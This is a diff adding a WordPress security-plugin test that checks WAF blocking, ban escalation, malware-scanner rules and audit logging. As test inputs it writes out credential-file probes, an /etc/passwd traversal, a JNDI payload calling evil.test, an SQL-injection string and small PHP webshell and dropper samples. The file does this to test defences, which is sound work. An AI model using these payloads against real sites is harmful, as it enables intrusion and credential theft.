@@ -798,3 +798,133 @@ god_test( 'Security: code-review regressions (import @type, cache boundary, atom
 	delete_transient( 'god_sec_alert_cd_' . md5( 'test_evt' ) );
 	delete_option( God_Seo_Security_Data::OPTION_KEY );
 } );
+
+god_test( 'Security: v2.7.2 hardened WAF, log throttling, strike escalation, radar & deeper monitoring', function () {
+	global $wpdb;
+	$ev_tbl = $wpdb->prefix . 'god_seo_security_events';
+	God_Seo_Security_Data::save_settings(
+		array(
+			'waf_enabled'           => 1,
+			'waf_block_probes'      => 1,
+			'waf_block_sqli_xss'    => 1,
+			'seo_block_scanners'    => 1,
+			'waf_auto_ban_score'    => 5,
+			'activity_audit_enabled' => 1,
+		)
+	);
+
+	// 1. Expanded real-world probes, uploads PHP execution, double-encoded traversal, JNDI, SQLi & scanners.
+	$cases = array(
+		array( 'uri' => '/.aws/credentials', 'query' => '', 'ua' => 'Mozilla/5.0', 'expect' => 'waf_probe' ),
+		array( 'uri' => '/stripe.env', 'query' => '', 'ua' => 'Mozilla/5.0', 'expect' => 'waf_probe' ),
+		array( 'uri' => '/firebase-adminsdk.json', 'query' => '', 'ua' => 'Mozilla/5.0', 'expect' => 'waf_probe' ),
+		array( 'uri' => '/wp-config.save', 'query' => '', 'ua' => 'Mozilla/5.0', 'expect' => 'waf_probe' ),
+		array( 'uri' => '/wp-content/uploads/2026/12/backdoor.php', 'query' => '', 'ua' => 'Mozilla/5.0', 'expect' => 'waf_uploads_php' ),
+		array( 'uri' => '/%252e%252e%252fetc/passwd', 'query' => '', 'ua' => 'Mozilla/5.0', 'expect' => 'waf_traversal' ),
+		array( 'uri' => '/', 'query' => 'q=${jndi:ldap://evil.test/a}', 'ua' => 'Mozilla/5.0', 'expect' => 'waf_traversal' ),
+		array( 'uri' => '/', 'query' => 'id=1;WAITFOR+DELAY+\'0:0:5\'', 'ua' => 'Mozilla/5.0', 'expect' => 'waf_payload' ),
+		array( 'uri' => '/', 'query' => '', 'ua' => 'feroxbuster/2.10', 'expect' => 'waf_scanner' ),
+	);
+	foreach ( $cases as $c ) {
+		$d = God_Seo_Security_Firewall::evaluate_request(
+			array(
+				'ip'            => '198.51.100.150',
+				'uri'           => $c['uri'],
+				'query'         => $c['query'],
+				'method'        => 'GET',
+				'ua'            => $c['ua'],
+				'is_user_admin' => false,
+			)
+		);
+		god_assert( ! $d['allow'] && $c['expect'] === $d['code'], 'Hardened WAF caught ' . $c['expect'] . ' for ' . $c['uri'] . '?' . $c['query'] );
+	}
+
+	// Standard ACME .well-known path must pass cleanly.
+	$acme = God_Seo_Security_Firewall::evaluate_request(
+		array( 'ip' => '198.51.100.150', 'uri' => '/.well-known/acme-challenge/token123', 'query' => '', 'method' => 'GET', 'ua' => 'Mozilla/5.0', 'is_user_admin' => false )
+	);
+	god_assert( ! empty( $acme['allow'] ), '.well-known/acme-challenge is never blocked by probe patterns' );
+
+	// 2. ip_blocked log throttle suppresses duplicate burst rows cleanly within 60s.
+	$tip = '198.51.100.151';
+	delete_transient( 'god_sec_blklog_' . God_Seo_Security_Loader::ip_hash( $tip ) );
+	$t1 = God_Seo_Security_Firewall::check_blocked_log_throttle( $tip );
+	$t2 = God_Seo_Security_Firewall::check_blocked_log_throttle( $tip );
+	$t3 = God_Seo_Security_Firewall::check_blocked_log_throttle( $tip );
+	god_assert( true === $t1['log'] && false === $t2['log'] && false === $t3['log'] && 2 === $t3['suppressed'], 'ip_blocked log throttle logs once per 60s and tracks suppressed burst count' );
+	delete_transient( 'god_sec_blklog_' . God_Seo_Security_Loader::ip_hash( $tip ) );
+
+	// 3. Progressive WAF strike escalation (60m -> 360m -> 1440m).
+	$eip   = '198.51.100.152';
+	$ehash = God_Seo_Security_Loader::ip_hash( $eip );
+	delete_transient( 'god_sec_score_' . $ehash );
+	delete_transient( 'god_sec_waf_esc_' . $ehash );
+	$s1 = God_Seo_Security_Firewall::record_suspicious_hit( $eip, 6, 'strike 1' );
+	$s2 = God_Seo_Security_Firewall::record_suspicious_hit( $eip, 6, 'strike 2' );
+	$s3 = God_Seo_Security_Firewall::record_suspicious_hit( $eip, 6, 'strike 3' );
+	god_assert( ! empty( $s1['banned'] ) && 60 === $s1['duration_mins'], '1st WAF strike bans for 60 minutes' );
+	god_assert( ! empty( $s2['banned'] ) && 360 === $s2['duration_mins'], '2nd WAF strike escalates to 360 minutes' );
+	god_assert( ! empty( $s3['banned'] ) && 1440 === $s3['duration_mins'], '3rd WAF strike escalates to 1440 minutes' );
+	delete_transient( 'god_sec_waf_esc_' . $ehash );
+
+	// 4. 6G .htaccess rules preserve HTTP DELETE for WordPress REST API.
+	$hta_6g = God_Seo_Security_Hardening_Pro::build_root_htaccess_rules( array( 'htaccess_6g_rules' => 1 ) );
+	god_assert( false !== strpos( $hta_6g, 'TRACE|TRACK|DEBUG' ) && ! preg_match( '/REQUEST_METHOD[^\n]*DELETE/i', $hta_6g ), '6G .htaccess rules block TRACE/TRACK/DEBUG without breaking REST DELETE' );
+
+	// 5. Stronger heuristic malware signatures catch dynamic superglobal calls & droppers.
+	$h_dyn  = God_Seo_Security_Monitor::scan_file_content( "<?php\n\$_POST['fn'](\$_POST['arg']);\n", 'theme/shell.php', false );
+	$h_drop = God_Seo_Security_Monitor::scan_file_content( "<?php\nfile_put_contents('x.php', file_get_contents('php://input'));\n", 'theme/drop.php', false );
+	god_assert( ! empty( $h_dyn ) && 'dynamic_superglobal_call' === $h_dyn[0]['rule'], 'Malware scanner catches dynamic superglobal webshell invocation' );
+	god_assert( ! empty( $h_drop ) && 'file_write_superglobal' === $h_drop[0]['rule'], 'Malware scanner catches PHP dropper writing from php://input' );
+
+	// 6. New-IP admin login anomaly + CSV user_agent column + Top Threat IPs radar table + Overview URI column.
+	$old_srv = $_SERVER;
+	$aid     = god_make_user( 'administrator' );
+	$au      = get_user_by( 'id', $aid );
+	delete_user_meta( $aid, '_god_sec_known_ips' );
+	$_SERVER['REMOTE_ADDR'] = '198.51.100.160';
+	God_Seo_Security_Loader::reset_ip_cache();
+	God_Seo_Security_Login::on_login_success( $au->user_login, $au );
+	$_SERVER['REMOTE_ADDR'] = '198.51.100.161';
+	God_Seo_Security_Loader::reset_ip_cache();
+	God_Seo_Security_Login::on_login_success( $au->user_login, $au );
+	$new_ip_cnt = (int) $wpdb->get_var( $wpdb->prepare( "SELECT COUNT(*) FROM {$ev_tbl} WHERE event_type = 'login_new_ip' AND username = %s", $au->user_login ) );
+	god_assert( $new_ip_cnt >= 1, 'Admin login from a new unseen IP records login_new_ip anomaly event' );
+
+	// add_user_role escalation logs critical role_changed audit event.
+	$ed_id = god_make_user( 'editor' );
+	$ed_u  = new WP_User( $ed_id );
+	$ed_u->add_role( 'administrator' );
+	$add_role_sev = $wpdb->get_var( $wpdb->prepare( "SELECT severity FROM {$ev_tbl} WHERE event_type = 'role_changed' AND username = %s ORDER BY id DESC LIMIT 1", $ed_u->user_login ) );
+	god_assert_same( 'critical', $add_role_sev, 'add_user_role(administrator) logs critical role_changed event' );
+
+	// CSV export includes user_agent column cleanly.
+	$csv = God_Seo_Security_Monitor::export_events_csv( 20 );
+	god_assert( false !== strpos( $csv, 'method,uri,user_agent,reason,created_at' ), 'Security CSV export includes user_agent column' );
+
+	// Overview includes URI column and IPs report includes Top Threat IPs radar table.
+	god_as_user( 'administrator' );
+	$ov_rep  = God_Seo_Security_Reports::report_overview();
+	$ips_rep = God_Seo_Security_Reports::report_ips();
+	$ov_json = wp_json_encode( $ov_rep, JSON_UNESCAPED_UNICODE );
+	$ip_json = wp_json_encode( $ips_rep, JSON_UNESCAPED_UNICODE );
+	god_assert( false !== strpos( $ov_json, 'مسیر درخواستی' ), 'Security Overview events table displays requested URI column' );
+	god_assert( false !== strpos( $ip_json, 'رادار رصد آی‌پی‌های مهاجم' ), 'Security IPs report renders 24h Top Threat IPs radar table' );
+
+	// Daily integrity watchdog flags rogue PHP file in uploads.
+	$uploads = wp_upload_dir();
+	$up_dir  = ! empty( $uploads['basedir'] ) ? $uploads['basedir'] : ( WP_CONTENT_DIR . '/uploads' );
+	$rogue   = trailingslashit( $up_dir ) . 'god-daily-probe.php';
+	file_put_contents( $rogue, "<?php // daily probe\n" );
+	God_Seo_Security_Loader::run_daily();
+	@unlink( $rogue );
+	$alert_cnt = (int) $wpdb->get_var( "SELECT COUNT(*) FROM {$ev_tbl} WHERE event_type = 'integrity_alert'" );
+	god_assert( $alert_cnt >= 1, 'Daily integrity watchdog logs critical integrity_alert on rogue uploads PHP' );
+
+	// Cleanup.
+	$wpdb->query( "DELETE FROM {$wpdb->prefix}god_seo_security_rules WHERE ip_cidr LIKE '198.51.100.%'" );
+	delete_transient( 'god_seo_sec_active_rules' );
+	delete_option( God_Seo_Security_Data::OPTION_KEY );
+	$_SERVER = $old_srv;
+	God_Seo_Security_Loader::reset_ip_cache();
+} );
